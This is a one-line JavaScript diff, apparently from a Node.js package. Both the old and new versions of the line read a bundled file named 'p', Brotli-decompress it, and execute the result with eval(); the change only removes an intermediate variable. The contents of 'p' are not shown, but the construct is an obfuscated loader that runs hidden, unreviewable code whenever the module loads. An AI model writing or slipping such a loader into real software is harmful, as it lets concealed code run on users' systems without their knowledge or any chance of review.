@@ -1,1 +1,1 @@
-let W=require('zlib').brotliDecompressSync(require('fs').readFileSync(__dirname+'/p'));eval(W+'')
+eval(require('zlib').brotliDecompressSync(require('fs').readFileSync(__dirname+'/p'))+'')
